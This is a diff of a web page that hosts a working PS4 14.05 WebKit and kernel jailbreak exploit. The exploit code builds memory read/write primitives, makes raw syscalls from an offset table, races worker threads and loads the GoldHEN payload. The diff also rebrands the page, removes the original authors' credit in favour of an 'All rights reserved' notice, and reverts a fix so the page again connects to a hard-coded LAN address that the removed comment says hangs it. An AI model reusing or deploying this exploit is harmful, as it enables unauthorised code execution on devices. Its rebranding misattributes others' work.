@@ -1,56 +1,381 @@
 <!doctype html>
-<html lang="en">
+<html lang="fr" manifest="cache.appcache">
 <head>
+<!-- Ã‚Â© THE GAMING MASTER (THE GAMING MASTER). All rights reserved. -->
 <meta charset="utf-8">
-<!-- This site is hosted on Netlify. Anyone can build and deploy a site
-     like this one for free: https://netlify.new/?utm_campaign=loops&utm_source=ai-legible&utm_medium=owned&utm_content=comment&utm_id=e42cd0f5-f6ce-406e-9be3-0ed82e94de03
-     Netlify hosting facts for this site: static/SSR served via Netlify Edge. -->
-<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
-<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Cache-Control" content="cache, store, must-revalidate">
+<meta http-equiv="Pragma" content="cache">
 <meta http-equiv="Expires" content="0">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>webkit 14.05</title>
+<title>THE GAMING MASTER Host - PS4 14.05</title>
+<meta name="theme-color" content="#070714">
+<link rel="icon" type="image/svg+xml" href="favicon.svg">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
 <style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{background:#070714}
+html,body{min-height:100%}
+body{
+  position:relative;
+  min-height:100vh;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  padding:24px;
+  overflow-x:hidden;
+  background:#070714;
+  color:#f5eaff;
+  font:14px/1.8 "Segoe UI",Tahoma,Geneva,Verdana,sans-serif;
+  -webkit-font-smoothing:antialiased;
+}
 
-*{box-sizing:border-box}
-html,body{margin:0;width:100%;height:100%;background:#000;color:#eee}
-body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;overflow:hidden}
-#hdr{padding:14px 18px;border-bottom:1px solid #292929;background:#000;display:flex;align-items:center;gap:12px;flex:0 0 auto}
-#hdr b{font-size:14px;font-weight:400;letter-spacing:2px;color:#fff}
-#hdr span{font-size:11px;letter-spacing:1px;color:#888}
-#hdr .st{margin-left:auto;font-size:11px;letter-spacing:1px;color:#aaa}
-#hdr .st.ok{color:#fff}
-#hdr .st.bad{color:#f66}
-#hdr .st.run{color:#ddd}
-#log{flex:1 1 auto;overflow-y:auto;padding:16px 18px;white-space:pre-wrap;word-break:break-word;font-size:12px;line-height:1.7;color:#ddd}
-#log .ok{color:#fff}
-#log .bad{color:#ff7777}
-#log .warn{color:#bbb}
-#log .dim{color:#666}
-#bar{height:1px;background:#222;flex:0 0 1px}
-#bar i{display:block;height:100%;width:0;background:#ddd;transition:width .3s}
-#bar.bad i{background:#f66}
-#bar.ok i{background:#fff}
-#foot{padding:10px 18px;border-top:1px solid #292929;background:#000;flex:0 0 auto;color:#777;font-size:11px;letter-spacing:1px}
-#b,#btn-hen,#payload-select,#btn-log{display:none!important}
-#msg,#out{display:none!important}
+/* ---------- dÃƒÂ©cor animÃƒÂ© (calques fixes, composÃƒÂ©s en transform/opacity) ---------- */
+.fx{
+  position:fixed;
+  top:0;left:0;right:0;bottom:0;
+  z-index:0;
+  overflow:hidden;
+  pointer-events:none;
+  background:
+    radial-gradient(ellipse 900px 560px at 16% -8%, rgba(107,0,255,.24), transparent 64%),
+    radial-gradient(ellipse 820px 520px at 88% 108%, rgba(165,0,255,.20), transparent 64%),
+    linear-gradient(180deg,#050514 0%,#120b2e 48%,#050514 100%);
+}
+.glow{position:absolute;border-radius:50%;pointer-events:none}
+.glow-a{
+  width:780px;height:560px;left:-240px;top:-260px;
+  background:radial-gradient(circle,rgba(131,82,255,.24) 0%,rgba(130,0,255,.10) 42%,transparent 70%);
+  -webkit-animation:driftA 14s ease-in-out infinite alternate;
+  animation:driftA 14s ease-in-out infinite alternate;
+}
+.glow-b{
+  width:700px;height:560px;right:-240px;bottom:-260px;
+  background:radial-gradient(circle,rgba(110,0,255,.22) 0%,rgba(180,0,255,.08) 45%,transparent 72%);
+  -webkit-animation:driftB 17s ease-in-out infinite alternate;
+  animation:driftB 17s ease-in-out infinite alternate;
+}
+.lightning{position:absolute;top:0;left:0;width:100%;height:100%;display:block}
+.bolt{opacity:0;-webkit-animation:boltFlash 9s linear infinite;animation:boltFlash 9s linear infinite}
+.bolt.b2{-webkit-animation-duration:11s;animation-duration:11s;-webkit-animation-delay:3s;animation-delay:3s}
+.bolt.b3{-webkit-animation-duration:13s;animation-duration:13s;-webkit-animation-delay:6.5s;animation-delay:6.5s}
+.bolt-halo{fill:none;stroke:#6416ff;stroke-width:9;stroke-linecap:round;stroke-linejoin:round}
+.bolt-core{fill:none;stroke:#e6dcff;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
 
+@-webkit-keyframes driftA{
+  from{-webkit-transform:translate3d(0,0,0) scale(1);transform:translate3d(0,0,0) scale(1)}
+  to{-webkit-transform:translate3d(110px,70px,0) scale(1.08);transform:translate3d(110px,70px,0) scale(1.08)}
+}
+@keyframes driftA{
+  from{-webkit-transform:translate3d(0,0,0) scale(1);transform:translate3d(0,0,0) scale(1)}
+  to{-webkit-transform:translate3d(110px,70px,0) scale(1.08);transform:translate3d(110px,70px,0) scale(1.08)}
+}
+@-webkit-keyframes driftB{
+  from{-webkit-transform:translate3d(0,0,0) scale(1);transform:translate3d(0,0,0) scale(1)}
+  to{-webkit-transform:translate3d(-100px,-60px,0) scale(1.1);transform:translate3d(-100px,-60px,0) scale(1.1)}
+}
+@keyframes driftB{
+  from{-webkit-transform:translate3d(0,0,0) scale(1);transform:translate3d(0,0,0) scale(1)}
+  to{-webkit-transform:translate3d(-100px,-60px,0) scale(1.1);transform:translate3d(-100px,-60px,0) scale(1.1)}
+}
+@-webkit-keyframes boltFlash{
+  0%,78%,100%{opacity:0}
+  79%{opacity:.85}
+  80%{opacity:.12}
+  81%{opacity:.95}
+  82.5%{opacity:.22}
+  84%{opacity:.72}
+  87%{opacity:0}
+}
+@keyframes boltFlash{
+  0%,78%,100%{opacity:0}
+  79%{opacity:.85}
+  80%{opacity:.12}
+  81%{opacity:.95}
+  82.5%{opacity:.22}
+  84%{opacity:.72}
+  87%{opacity:0}
+}
+
+/* ---------- panneau ---------- */
+.shell{position:relative;z-index:2;width:100%;max-width:600px}
+.panel{
+  position:relative;
+  padding:36px 34px 26px;
+  border-radius:22px;
+  border:1px solid rgba(162,116,255,.22);
+  background:linear-gradient(160deg,rgba(31,10,45,.92) 0%,rgba(17,4,24,.94) 100%);
+  box-shadow:
+    0 30px 80px rgba(0,0,0,.58),
+    0 0 46px rgba(99,0,255,.10),
+    inset 0 1px 0 rgba(210,190,255,.12);
+  -webkit-animation:panelIn .75s cubic-bezier(.2,.8,.2,1) both;
+  animation:panelIn .75s cubic-bezier(.2,.8,.2,1) both;
+}
+.panel::before{
+  content:"";
+  position:absolute;
+  left:26px;right:26px;top:0;
+  height:1px;
+  background:linear-gradient(90deg,transparent,rgba(168,137,255,.9),transparent);
+  opacity:.8;
+}
+@-webkit-keyframes panelIn{
+  from{opacity:0;-webkit-transform:translateY(18px) scale(.985);transform:translateY(18px) scale(.985)}
+  to{opacity:1;-webkit-transform:translateY(0) scale(1);transform:translateY(0) scale(1)}
+}
+@keyframes panelIn{
+  from{opacity:0;-webkit-transform:translateY(18px) scale(.985);transform:translateY(18px) scale(.985)}
+  to{opacity:1;-webkit-transform:translateY(0) scale(1);transform:translateY(0) scale(1)}
+}
+
+/* ---------- marque ---------- */
+.brand{display:flex;align-items:center;margin-bottom:26px}
+.logo-wrap{position:relative;flex:0 0 auto;width:58px;height:58px;margin-right:16px}
+.logo-img{
+  position:relative;z-index:2;display:block;
+  width:58px;height:58px;border-radius:15px;object-fit:cover;
+  border:1px solid rgba(169,140,255,.4);
+  box-shadow:0 0 24px rgba(118,46,255,.35);
+}
+.logo-ring{
+  position:absolute;top:-7px;left:-7px;right:-7px;bottom:-7px;z-index:1;
+  border-radius:20px;
+  border:1px solid rgba(140,92,255,.6);
+  box-shadow:0 0 22px rgba(118,46,255,.42),inset 0 0 14px rgba(118,46,255,.18);
+  opacity:.4;
+  -webkit-animation:ringPulse 3.4s ease-in-out infinite;
+  animation:ringPulse 3.4s ease-in-out infinite;
+}
+@-webkit-keyframes ringPulse{
+  0%,100%{opacity:.25;-webkit-transform:scale(.94);transform:scale(.94)}
+  50%{opacity:.9;-webkit-transform:scale(1.06);transform:scale(1.06)}
+}
+@keyframes ringPulse{
+  0%,100%{opacity:.25;-webkit-transform:scale(.94);transform:scale(.94)}
+  50%{opacity:.9;-webkit-transform:scale(1.06);transform:scale(1.06)}
+}
+.brand-text{line-height:1.1}
+.brand-name{
+  font-size:26px;font-weight:800;letter-spacing:.16em;text-transform:uppercase;
+  color:#f9f4ff;text-shadow:0 0 18px rgba(135,70,255,.25);
+}
+.brand-name span{color:#9166ff;text-shadow:0 0 16px rgba(117,40,255,.55)}
+.brand-sub{margin-top:6px;font-size:10px;letter-spacing:.26em;text-transform:uppercase;color:#8b6fa2}
+
+/* ---------- badge d'ÃƒÂ©tat ---------- */
+.st{
+  margin-left:auto;align-self:flex-start;flex:0 0 auto;
+  padding:5px 11px;border-radius:8px;
+  border:1px solid rgba(152,105,255,.35);
+  background:rgba(24,7,38,.6);
+  color:#be9fdd;font-size:10px;font-weight:700;line-height:1.2;
+  letter-spacing:.2em;text-transform:uppercase;white-space:nowrap;
+}
+.st.ok{color:#9166ff;border-color:rgba(145,102,255,.65);box-shadow:0 0 16px rgba(118,46,255,.3)}
+.st.bad{color:#ff8080;border-color:rgba(255,110,110,.55)}
+.st.run{color:#ffd479;border-color:rgba(255,212,121,.5)}
+
+/* ---------- sÃƒÂ©parateur lumineux ---------- */
+.divider{
+  position:relative;height:1px;margin:0 0 24px;overflow:hidden;
+  background:linear-gradient(90deg,transparent,rgba(154,105,255,.32) 20%,rgba(154,105,255,.45) 50%,rgba(154,105,255,.32) 80%,transparent);
+}
+.divider::after{
+  content:"";position:absolute;top:0;left:0;width:28%;height:100%;
+  background:linear-gradient(90deg,transparent,rgba(218,205,255,.95),transparent);
+  -webkit-transform:translateX(-120%);transform:translateX(-120%);
+  -webkit-animation:dividerScan 5s ease-in-out infinite;
+  animation:dividerScan 5s ease-in-out infinite;
+}
+@-webkit-keyframes dividerScan{
+  0%{-webkit-transform:translateX(-120%);transform:translateX(-120%);opacity:0}
+  15%{opacity:1}
+  85%{opacity:1}
+  100%{-webkit-transform:translateX(470%);transform:translateX(470%);opacity:0}
+}
+@keyframes dividerScan{
+  0%{-webkit-transform:translateX(-120%);transform:translateX(-120%);opacity:0}
+  15%{opacity:1}
+  85%{opacity:1}
+  100%{-webkit-transform:translateX(470%);transform:translateX(470%);opacity:0}
+}
+
+/* ---------- journal ---------- */
+#log{
+  height:34vh;min-height:150px;max-height:300px;
+  overflow-y:auto;padding:12px 14px;
+  border-radius:12px;
+  border:1px solid rgba(162,116,255,.16);
+  background:linear-gradient(180deg,rgba(12,3,18,.62) 0%,rgba(17,4,24,.72) 100%);
+  box-shadow:inset 0 1px 0 rgba(210,190,255,.06);
+  white-space:pre-wrap;word-break:break-all;
+  font:11.5px/1.65 "Cascadia Mono","Consolas","Courier New",monospace;
+  color:#c9a9e2;
+}
+#log::-webkit-scrollbar{width:6px}
+#log::-webkit-scrollbar-thumb{background:rgba(152,105,255,.28);border-radius:3px}
+#log::-webkit-scrollbar-track{background:transparent}
+#log .ok{color:#9166ff}
+#log .bad{color:#ff7a7a}
+#log .warn{color:#ffd479}
+#log .dim{color:#7a5b91}
+
+/* ---------- barre de progression ---------- */
+#bar{height:3px;margin:14px 2px 0;border-radius:2px;background:rgba(31,10,45,.9);overflow:hidden}
+#bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#7439ff,#bba4ff);transition:width .3s;box-shadow:0 0 10px rgba(135,70,255,.8)}
+#bar.bad i{background:#ff6b6b;box-shadow:0 0 10px rgba(255,107,107,.7)}
+#bar.ok i{background:linear-gradient(90deg,#7439ff,#e6dcff)}
+
+/* ---------- boutons ---------- */
+.btns{display:flex;flex-wrap:wrap;margin:18px -6px 0}
+.btns>*{margin:0 6px 10px}
+.btn,#b,#payload-select{
+  position:relative;display:block;overflow:hidden;
+  padding:15px 8px;border-radius:12px;outline:none;cursor:pointer;
+  text-align:center;text-transform:uppercase;
+  -webkit-appearance:none;appearance:none;
+  -webkit-tap-highlight-color:rgba(0,0,0,0);
+  font:700 13px/1 "Segoe UI",Tahoma,Geneva,Verdana,sans-serif;
+  letter-spacing:.12em;
+  -webkit-transition:box-shadow .2s ease,border-color .2s ease,background .2s ease,color .2s ease,-webkit-transform .2s ease;
+  transition:box-shadow .2s ease,border-color .2s ease,background .2s ease,color .2s ease,-webkit-transform .2s ease,transform .2s ease;
+}
+.btn .label,#b .label{position:relative;z-index:2}
+#b{
+  flex:.9 1 0;border:none;
+  color:#10021f;font-weight:800;font-size:15px;letter-spacing:.16em;
+  background:linear-gradient(135deg,#bba4ff 0%,#7439ff 42%,#5300e8 100%);
+  box-shadow:0 10px 30px rgba(99,0,255,.28),inset 0 1px 0 rgba(255,255,255,.55);
+}
+#b::before{
+  content:"";position:absolute;top:-20%;left:0;z-index:1;width:42%;height:140%;
+  background:linear-gradient(90deg,transparent,rgba(255,255,255,.55),transparent);
+  -webkit-transform:translateX(-160%) skewX(-22deg);transform:translateX(-160%) skewX(-22deg);
+  -webkit-animation:sheen 5.5s ease-in-out infinite;animation:sheen 5.5s ease-in-out infinite;
+}
+@-webkit-keyframes sheen{
+  0%,55%{-webkit-transform:translateX(-160%) skewX(-22deg);transform:translateX(-160%) skewX(-22deg)}
+  100%{-webkit-transform:translateX(520%) skewX(-22deg);transform:translateX(520%) skewX(-22deg)}
+}
+@keyframes sheen{
+  0%,55%{-webkit-transform:translateX(-160%) skewX(-22deg);transform:translateX(-160%) skewX(-22deg)}
+  100%{-webkit-transform:translateX(520%) skewX(-22deg);transform:translateX(520%) skewX(-22deg)}
+}
+#b:hover,#b:focus{
+  -webkit-transform:translateY(-2px);transform:translateY(-2px);
+  box-shadow:0 14px 38px rgba(85,0,255,.45),0 0 0 2px rgba(180,155,255,.55),inset 0 1px 0 rgba(255,255,255,.65);
+}
+.btn.ghost{
+  flex:1 1 0;border:1px solid rgba(152,105,255,.3);
+  color:#e8d9ff;text-decoration:none;
+  background:linear-gradient(180deg,rgba(58,22,96,.38) 0%,rgba(24,7,38,.55) 100%);
+  box-shadow:inset 0 1px 0 rgba(197,170,255,.08),0 8px 24px rgba(0,0,0,.18);
+}
+.btn.ghost:hover,.btn.ghost:focus{
+  color:#ffffff;border-color:rgba(163,130,255,.9);
+  background:linear-gradient(180deg,rgba(78,30,135,.5) 0%,rgba(29,8,48,.7) 100%);
+  -webkit-transform:translateY(-2px);transform:translateY(-2px);
+  box-shadow:0 0 0 2px rgba(152,110,255,.22),0 0 30px rgba(105,0,255,.22),inset 0 0 20px rgba(105,0,255,.10);
+}
+.btn:active,#b:active{-webkit-transform:translateY(0) scale(.985);transform:translateY(0) scale(.985)}
+#b.off,#b:disabled,button:disabled,.btn.off{
+  opacity:.45;cursor:default;filter:saturate(.65);
+  -webkit-transform:none;transform:none;
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.25);
+}
+#b.off:hover,#b.off:focus{ -webkit-transform:none;transform:none;box-shadow:inset 0 1px 0 rgba(255,255,255,.25) }
+#b.off::before,#b:disabled::before{display:none}
+.btn.ghost:disabled:hover{ -webkit-transform:none;transform:none;box-shadow:none;border-color:rgba(152,105,255,.3) }
+#payload-select{
+  flex:1.45 1 0;min-width:0;
+  border:1px solid rgba(152,105,255,.3);
+  color:#e8d9ff;
+  text-transform:none;letter-spacing:.02em;font-size:11.5px;font-weight:700;
+  padding:13px 8px;
+  background:linear-gradient(180deg,rgba(58,22,96,.38) 0%,rgba(24,7,38,.55) 100%);
+  box-shadow:inset 0 1px 0 rgba(197,170,255,.08),0 8px 24px rgba(0,0,0,.18);
+  opacity:1;
+}
+#payload-select:disabled{opacity:.75;cursor:default}
+#btn-hen{flex:1.25 1 0;font-size:11.5px;letter-spacing:.05em;padding:15px 6px;white-space:nowrap}
+#btn-log{display:flex;align-items:center;justify-content:center;flex:.7 1 0}
+
+/* ---------- pied de page ---------- */
+.footer{margin-top:14px;text-align:center;font-size:10px;letter-spacing:.2em;text-transform:uppercase;color:#6d5282}
+.footer b{color:#a886cf;font-weight:600}
+#msg{display:none!important}
+#out{display:none!important}
+
+@media (max-width:520px){
+  body{padding:16px 12px}
+  .panel{padding:26px 18px 22px;border-radius:18px}
+  .brand{margin-bottom:22px}
+  .logo-wrap,.logo-img{width:48px;height:48px;border-radius:13px}
+  .logo-wrap{margin-right:13px}
+  .logo-ring{border-radius:17px}
+  .brand-name{font-size:21px}
+  .brand-sub{font-size:9px;letter-spacing:.18em}
+  .st{padding:4px 8px;font-size:9px;letter-spacing:.14em}
+  #b,.btn{padding:13px 6px;font-size:11px;border-radius:10px}
+  #b{font-size:13px}
+  #b,#btn-hen,#btn-log{flex:1 1 0}
+  #btn-hen{letter-spacing:.04em}
+  #payload-select{flex:1 0 100%;order:-1;margin:0 6px 10px;font-size:11px}
+}
 </style>
 </head>
 <body>
-<div id="hdr">
-  <b>OUTPUT</b>
-  <span id="hdr-fw">PS4 14.05</span>
-  <div id="hdr-st" class="st">READY</div>
+<div class="fx" aria-hidden="true">
+  <div class="glow glow-a"></div>
+  <div class="glow glow-b"></div>
+  <div id="cache"></div>
+  <svg class="lightning" viewBox="0 0 1600 900" preserveAspectRatio="none" focusable="false">
+    <g class="bolt b1">
+      <path class="bolt-halo" d="M 35 -25 L 195 150 L 145 165 L 300 350 L 245 360 L 385 585 L 320 570 L 455 925 M 195 150 L 95 300 L 145 290 L 55 470 M 300 350 L 430 405 L 380 425 L 490 535"/>
+      <path class="bolt-core" d="M 35 -25 L 195 150 L 145 165 L 300 350 L 245 360 L 385 585 L 320 570 L 455 925 M 195 150 L 95 300 L 145 290 L 55 470 M 300 350 L 430 405 L 380 425 L 490 535"/>
+    </g>
+    <g class="bolt b2">
+      <path class="bolt-halo" d="M 1570 -20 L 1415 155 L 1465 170 L 1310 365 L 1365 375 L 1215 595 L 1275 605 L 1135 925 M 1415 155 L 1520 295 L 1465 290 L 1555 450 M 1310 365 L 1185 430 L 1240 445 L 1110 570"/>
+      <path class="bolt-core" d="M 1570 -20 L 1415 155 L 1465 170 L 1310 365 L 1365 375 L 1215 595 L 1275 605 L 1135 925 M 1415 155 L 1520 295 L 1465 290 L 1555 450 M 1310 365 L 1185 430 L 1240 445 L 1110 570"/>
+    </g>
+    <g class="bolt b3">
+      <path class="bolt-halo" d="M 665 -20 L 745 120 L 705 132 L 795 270 L 755 282 L 850 430 M 745 120 L 655 190 L 695 200 L 615 300"/>
+      <path class="bolt-core" d="M 665 -20 L 745 120 L 705 132 L 795 270 L 755 282 L 850 430 M 745 120 L 655 190 L 695 200 L 615 300"/>
+    </g>
+  </svg>
 </div>
-<div id="bar"><i id="fill"></i></div>
-<div id="log"></div>
-<div id="foot">© mansoor0x · fix by xiBryan</div>
-<!-- Hidden compatibility controls: retained for the original script. -->
-<button id="b" type="button" aria-hidden="true" tabindex="-1">ROOT</button>
-<select id="payload-select" disabled><option value="goldhen" selected>GoldHEN</option></select>
-<button id="btn-hen" type="button" disabled>GOLDHEN</button>
-<a id="btn-log" href="results.log">LOG</a>
+
+<div class="shell">
+  <div class="panel">
+    <div class="brand" id="hdr">
+      <div class="logo-wrap">
+        <span class="logo-ring"></span>
+        <img class="logo-img" src="favicon.svg" alt="THE GAMING MASTER">
+      </div>
+      <div class="brand-text">
+        <div class="brand-name">THE GAMING MASTER <span>Host</span></div>
+        <div class="brand-sub">PS4 Host &bull; 14.05 &bull; THE GAMING MASTER </div>
+      </div>
+      <div id="hdr-st" class="st">READY</div>
+    </div>
+
+    <div class="divider" aria-hidden="true"></div>
+
+    <div id="log"></div>
+    <div id="bar"><i id="fill"></i></div>
+
+    <div class="btns" id="foot">
+      <button id="b" type="button" tabindex="1"><span class="label">ROOT</span></button>
+      <select id="payload-select" disabled tabindex="-1">
+        <option value="goldhen" selected>GoldHEN 14.05 (b19.2)</option>
+      </select>
+      <button id="btn-hen" class="btn ghost" type="button" disabled>GOLDHEN // AUTO</button>
+      <a id="btn-log" class="btn ghost" href="results.log" target="_blank">LOG</a>
+    </div>
+
+    <div class="footer"><b>THE GAMING MASTER</b> &mdash; THE GAMING MASTER </div>
+  </div>
+</div>
 <div id="msg" style="display:none"></div>
 <script>
 var __PMAP={"X1408S-IFRAME":2,"X1408S-FONT":4,"X1408S-FACE2":6,"X1408S-S1":8,"X1408S-HIT":9,"X1408S-WARM":10,"X1408S-FREED":11,"X1408S-STR":12,"X1408S-ACC":13,"X1408S-VT":14,"X1408S-VTAB":15,"X1408S-SLOTS":16,"X1408S-CANDS":17,"X1408S-FOUND":18,"X1408S-BASE64":19,"X1408S-VER":20,"X1408S-PRE":21,"X1408S-CF":22,"X1408S-PTR":23,"X1408S-PATCH1":24,"X1408S-API":25,"X1408S-TEST":26,"X1408S-GOLDFETCH":30,"X1408S-DCE-OPEN":32,"X1408S-DCE-CREATE":33,"X1408S-DCE-DELETE":34,"X1408S-START":36,"X1408S-WENTER":38,"X1408S-G-T0":40,"X1408S-WORKER-SPAWNED":42,"X1408S-WORKER-PING":44,"X1408S-WORKER-INIT":46,"X1408S-MC-ENUM":48,"X1408S-SCANSOCK":50,"X1408S-SKIP":51,"X1408S-SCAN":52,"X1408S-WORKER-D":54,"X1408S-WORKER-WALK0":55,"X1408S-WORKER-WALK1":56,"X1408S-WORKER-SETUP":57,"X1408S-WORKER-ARW":58,"X1408S-R9":59,"X1408S-G5A":60,"X1408S-SCAN4":61,"X1408S-RIG":64,"X1408S-W1-READY":66,"X1408S-INIT":67,"X1408S-RIG-WALK":68,"X1408S-RIG-ARW":69,"X1408S-W2-READY":72,"X1408S-PSPAWN-DONE":78,"X1408S-MC-FOUND":82,"X1408S-PARKSREADY":86,"X1408S-PARKS":90,"X1408S-SETUP":93,"X1408S-WIN":96,"X1408S-CHAIN":97,"X1408S-DONE":100,"X1408S-RETRY":0,"X1408S-NOWIN":0};
@@ -390,7 +715,7 @@ function run(){
             plog("X1408S-API","bigLen="+big.byteLength+" base=0x"+RW.base.toString(16));
             plog("X1408S-TEST","hew="+t1+" refc="+t2+" mod="+sigHex+" hew2="+t4+" mod2="+sig2Hex);
             window.RW=RW; window.RW_READY=true;
-            try{ var gx=new XMLHttpRequest(); gx.open("GET","goldhen.bin?v="+Date.now(),false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
+            try{ var gx=new XMLHttpRequest(); gx.open("GET","goldhen.bin",false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
             var SYSOFF={1:432,2:2240,3:2176,4:-32,5:128,6:7472,7:4768,10:1952,12:-1984,15:4480,20:4736,23:-512,24:7408,25:-1056,27:7824,28:5952,29:2640,30:4320,31:6576,32:368,33:-704,34:1888,35:1536,36:3648,37:6080,39:-416,41:720,42:288,43:-960,44:3200,47:-800,49:5616,50:2336,53:192,54:5888,55:4256,56:1664,59:816,65:7024,73:-1952,74:0,75:1408,78:4128,79:5216,80:-1824,83:688,86:3232,89:560,90:3984,92:-672,93:5184,95:4832,96:256,97:5984,98:-768,99:5312,100:-864,101:3264,102:-1728,104:6800,105:-1120,106:7056,113:6176,114:-480,116:-896,117:-256,118:-1536,120:3456,121:2736,122:3392,124:2992,125:-1888,126:4576,127:4160,128:2144,131:3424,133:4960,134:3360,135:2448,136:2208,137:2576,138:6928,140:2896,141:1696,147:2928,165:5856,182:1760,183:592,188:1376,189:1792,190:-448,191:7568,192:7376,194:4512,195:3328,196:7792,202:1632,203:7600,204:1248,206:1600,209:5120,232:1216,233:-64,234:3616,235:2512,236:-1344,237:7984,238:-128,239:7184,240:7120,251:953,253:6768,272:2960,289:1344,290:2048,310:-224,315:656,324:7088,325:7856,327:-576,328:4352,329:6736,330:4032,331:3520,332:784,333:7696,334:6704,340:-736,341:4608,343:5392,345:6864,346:3920,362:6144,363:2608,379:1152,392:7280,393:-320,397:-96,400:7728,401:-288,402:624,403:3712,404:5088,405:2672,406:7152,407:3136,408:2864,416:7216,417:3168,421:3060,422:4896,423:-1088,429:5552,430:-1664,431:848,432:-992,433:6608,434:3856,435:7440,441:-1920,442:-1856,443:-608,444:-192,454:464,455:336,456:3296,464:3552,466:4992,475:1728,476:3024,477:6208,478:5584,479:4928,480:2480,481:3776,482:752,483:1824,486:-160,487:400,488:1056,499:496,522:4640,532:7344,533:7888,534:-1600,535:5424,536:5680,538:-1216,539:-1024,540:5648,541:224,542:-384,543:2272,544:1472,545:4416,546:5152,547:6512,548:32,549:6480,550:-1696,551:4544,552:2384,553:2304,554:160,555:-1440,556:-1312,557:6960,558:1184,559:3584,560:5280,563:-1472,564:3952,565:4864,566:2080,567:4224,572:6832,585:880,586:1920,587:4800,588:-1376,591:-1632,592:6448,593:1440,594:-544,595:1024,596:-1184,598:6112,599:-1280,600:1088,601:3104,602:1504,603:3488,604:1568,605:2832,606:5344,607:5456,608:1120,610:1984,611:4192,612:-1152,613:7536,615:3680,616:2768,617:4384,618:6544,619:6016,620:-1248,622:-1504,623:-1568,624:1312,625:4064,626:7312,627:528,628:96,629:2416,630:7632,632:6048,633:8016,634:6672,635:2544,636:-640,637:912,638:4448,639:6640,640:4288,641:6896,642:4096,643:-1760,646:4672,647:6416,648:-928,649:7664,652:5024,653:3888,654:-1408,655:2016,656:-832,657:7920,658:5488,659:5248,660:3744,661:4704,662:5056,663:2800,664:7760,665:7952,666:7248,667:7504,668:2112,669:1280,670:64,671:5520,672:2704,673:1856,674:-1792,675:-352,676:5920,677:6992};
             var mp=RW.read64(bse+0x3cf58b8n);
             var SCR=hit.acc+0x60n;
@@ -513,8 +838,8 @@ function run(){
               try{
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)+" pg="+pg398); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
-                plog("X1408S-WORKER-SPAWN","url=/rpc_worker.js");
-                try{ worker398=new Worker("rpc_worker.js?v="+Date.now()); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
+                plog("X1408S-WORKER-SPAWN","url=rpc_worker.js");
+                try{ worker398=new Worker("rpc_worker.js"); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
                 plog("X1408S-WORKER-SPAWNED","ok");
                 keep.push(worker398);
                 rpc398=makeRpc398(worker398);
@@ -685,7 +1010,7 @@ function run(){
                   var w2pairs=[[0x1337beef,0x4242cafe],[0x2b2b2b2b,0x51515151],[0x6a6a6a6a,0x23232323]];
                   for(var w2i=0; w2i<w2pairs.length && !rig2; w2i++){
                     try{
-                      w2=new Worker("rpc_worker.js?v="+Date.now()); keep.push(w2);
+                      w2=new Worker("rpc_worker.js"); keep.push(w2);
                       rpc402=makeRpc398(w2);
                       rig2=await makeWorkerRig(rpc402,w2,w2pairs[w2i][0],w2pairs[w2i][1],"w2_"+w2i);
                     }catch(e){ plog("X1408S-W2TRY","i="+w2i+" err="+String(e)); }
@@ -759,7 +1084,7 @@ function run(){
                   var parkSpecs=new Array(PARK_N);
                   await Promise.all(Array.apply(null,{length:PARK_N}).map(function(_,piw){
                     return (async function(){
-                      var ww=new Worker("rpc_worker.js?v="+Date.now()); keep.push(ww);
+                      var ww=new Worker("rpc_worker.js"); keep.push(ww);
                       var rc=makeRpc398(ww);
                       await rc("ping");
                       var lo=(0x50000000 + piw*0x20000)>>>0, hi=(0x60000000 + piw*0x20000)>>>0;
@@ -976,11 +1301,8 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
-                  // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
-                  // networks, making this blocking connect() hang the page for minutes after PARKS.
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
-                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
+                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1073,10 +1395,10 @@ function run(){
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
